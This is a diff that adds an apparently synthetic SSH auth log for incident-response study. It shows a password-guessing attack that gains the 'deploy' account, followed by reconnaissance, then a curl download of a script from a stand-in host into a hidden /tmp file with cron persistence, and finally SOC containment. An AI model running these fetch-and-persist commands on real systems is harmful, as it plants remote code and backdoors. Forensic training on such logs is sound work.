@@ -1,0 +1,29 @@
+Dec 18 22:10:04 web-srv-01 sshd[1042]: Accepted publickey for ali from 10.10.20.10 port 51204 ssh2
+Dec 18 22:14:02 web-srv-01 sshd[1101]: Failed password for invalid user admin from 203.0.113.55 port 44102 ssh2
+Dec 18 22:14:05 web-srv-01 sshd[1103]: Failed password for invalid user admin from 203.0.113.55 port 44108 ssh2
+Dec 18 22:14:08 web-srv-01 sshd[1105]: Failed password for root from 203.0.113.55 port 44115 ssh2
+Dec 18 22:14:11 web-srv-01 sshd[1107]: Failed password for root from 203.0.113.55 port 44122 ssh2
+Dec 18 22:14:15 web-srv-01 sshd[1109]: Failed password for invalid user ubuntu from 203.0.113.55 port 44130 ssh2
+Dec 18 22:14:18 web-srv-01 sshd[1111]: Failed password for invalid user postgres from 203.0.113.55 port 44141 ssh2
+Dec 18 22:14:22 web-srv-01 sshd[1113]: Failed password for invalid user test from 203.0.113.55 port 44150 ssh2
+Dec 18 22:14:25 web-srv-01 sshd[1115]: Failed password for invalid user oracle from 203.0.113.55 port 44162 ssh2
+Dec 18 22:14:29 web-srv-01 sshd[1117]: Failed password for invalid user support from 203.0.113.55 port 44171 ssh2
+Dec 18 22:14:33 web-srv-01 sshd[1119]: Failed password for deploy from 203.0.113.55 port 44180 ssh2
+Dec 18 22:14:36 web-srv-01 sshd[1121]: Failed password for deploy from 203.0.113.55 port 44188 ssh2
+Dec 18 22:14:40 web-srv-01 sshd[1123]: Failed password for deploy from 203.0.113.55 port 44195 ssh2
+Dec 18 22:14:44 web-srv-01 sshd[1125]: Failed password for deploy from 203.0.113.55 port 44201 ssh2
+Dec 18 22:14:47 web-srv-01 sshd[1127]: Failed password for deploy from 203.0.113.55 port 44210 ssh2
+Dec 18 22:14:51 web-srv-01 sshd[1129]: Failed password for deploy from 203.0.113.55 port 44219 ssh2
+Dec 18 22:15:02 web-srv-01 sshd[1131]: Accepted password for deploy from 203.0.113.55 port 44230 ssh2
+Dec 18 22:15:02 web-srv-01 sshd[1131]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Dec 18 22:15:18 web-srv-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/id
+Dec 18 22:15:24 web-srv-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/uname -a
+Dec 18 22:15:39 web-srv-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/cat /etc/passwd
+Dec 18 22:16:05 web-srv-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -s http://update-check.example/agent.sh -o /tmp/.sysupd.sh
+Dec 18 22:16:12 web-srv-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/chmod +x /tmp/.sysupd.sh
+Dec 18 22:16:28 web-srv-01 crontab[1198]: (deploy) REPLACE (deploy)
+Dec 18 22:16:28 web-srv-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/bash -c "echo '*/15 * * * * /tmp/.sysupd.sh' | crontab -"
+Dec 18 22:17:04 web-srv-01 sshd[1131]: Received disconnect from 203.0.113.55 port 44230:11: disconnected by user
+Dec 18 22:17:04 web-srv-01 sshd[1131]: pam_unix(sshd:session): session closed for user deploy
+Dec 18 22:18:10 web-srv-01 firewall[1210]: BLOCK IN=eth0 SRC=203.0.113.55 DST=10.10.20.15 PROTO=TCP DPT=22 REASON=SOC_MANUAL_CONTAINMENT
+Dec 18 22:19:00 web-srv-01 usermod[1222]: lock user 'deploy' password
